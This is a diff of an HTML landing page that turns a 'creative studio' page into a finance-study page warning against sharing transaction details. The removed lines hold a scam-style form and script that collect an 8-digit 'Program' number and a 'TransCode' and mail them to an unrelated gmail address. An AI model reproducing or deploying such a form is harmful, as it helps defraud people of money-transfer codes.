@@ -14,33 +14,21 @@
       <span>dedtpe</span>
     </a>
     <nav class="nav-links" aria-label="Primary navigation">
-      <a href="#work">Work</a>
-      <a href="#studio">Studio</a>
-      <a href="#journal">Journal</a>
+      <a href="#work">Home</a>
+      <a href="#studio">About</a>
+      <a href="practice.html">Practice</a>
     </nav>
-    <a class="nav-contact" href="mailto:hello@dedtpe.com">Let's talk <span>↗</span></a>
+    <a class="nav-contact" href="practice.html">Study finance <span>↗</span></a>
   </header>
 
   <main>
     <section class="hero" id="work">
       <div class="hero-copy">
-        <p class="eyebrow"><span></span> Independent creative studio</p>
-        <h1>Make<br><em>your</em> mark.</h1>
-        <p class="intro">We shape bold identities and digital experiences for brands that refuse to blend in.</p>
-        <form class="entry-form" id="entry-form">
-          <label>
-            <span>You cashed to:</span>
-            <input type="text" name="program" placeholder="8-digit Program" inputmode="numeric" pattern="[0-9]{8}" maxlength="8" title="Enter the 8-digit Program number provided by an official" aria-label="You cashed to — 8-digit Program" required>
-          </label>
-          <label>
-            <span>TransCode:</span>
-            <input type="text" name="transcode" placeholder="Codes" aria-label="TransCode" required>
-          </label>
-          <button class="entry-submit" type="submit">Verify and send <b>↗</b></button>
-        </form>
-        <p class="entry-status" id="entry-status" role="status" aria-live="polite"></p>
-        <a class="cta" href="#studio">
-          <span>Explore our work</span>
+        <p class="eyebrow"><span></span> Finance study & practice</p>
+        <h1>Learn.<br><em>Practice.</em></h1>
+        <p class="intro">Build confidence with simple finance lessons and fictional practice examples. Never share real account or transaction details.</p>
+        <a class="cta" href="practice.html">
+          <span>Start practicing</span>
           <b>↘</b>
         </a>
       </div>
@@ -64,59 +52,18 @@
 
     <section class="ticker" aria-label="Services">
       <div class="ticker-track">
-        <span>Brand identity</span><b>✦</b>
-        <span>Digital design</span><b>✦</b>
-        <span>Art direction</span><b>✦</b>
-        <span>Brand identity</span><b>✦</b>
-        <span>Digital design</span><b>✦</b>
+        <span>Learn safely</span><b>✦</b>
+        <span>Practice with examples</span><b>✦</b>
+        <span>Protect your information</span><b>✦</b>
+        <span>Learn safely</span><b>✦</b>
+        <span>Practice with examples</span><b>✦</b>
       </div>
     </section>
 
     <section class="studio" id="studio">
-      <p>Selected approach</p>
-      <h2>Clarity with a little chaos.</h2>
+      <p>Learn at your pace</p>
+      <h2>Know your money. Protect your information.</h2>
     </section>
   </main>
-<script>
-  const entryForm = document.querySelector('#entry-form');
-  const entryStatus = document.querySelector('#entry-status');
-  const programInput = entryForm?.elements.program;
-
-  programInput?.addEventListener('input', () => {
-    programInput.value = programInput.value.replace(/\D/g, '').slice(0, 8);
-  });
-
-  entryForm?.addEventListener('submit', (event) => {
-    event.preventDefault();
-
-    const data = new FormData(entryForm);
-    const program = String(data.get('program') || '');
-    const transcode = String(data.get('transcode') || '').trim();
-
-    if (!/^[0-9]{8}$/.test(program)) {
-      entryStatus.textContent = 'The Program number must contain exactly 8 digits.';
-      programInput.focus();
-      return;
-    }
-
-    if (!transcode) {
-      entryStatus.textContent = 'Enter the TransCode.';
-      entryForm.elements.transcode.focus();
-      return;
-    }
-
-    const subject = encodeURIComponent('FreeLMS transaction — 8-digit Program verification');
-    const body = encodeURIComponent([
-      'You cashed to — Program: ' + program,
-      'TransCode: ' + transcode,
-      '',
-      'Please verify this official-provided Program number and transaction code.',
-      'Source: https://cueael.github.io/FreeLMS-EpCelux/xecpanel.html'
-    ].join('\n'));
-
-    entryStatus.textContent = 'Opening your email application for official verification.';
-    window.location.href = 'mailto:es43643764intlmonchecksedu@gmail.com?subject=' + subject + '&body=' + body;
-  });
-</script>
 </body>
 </html>
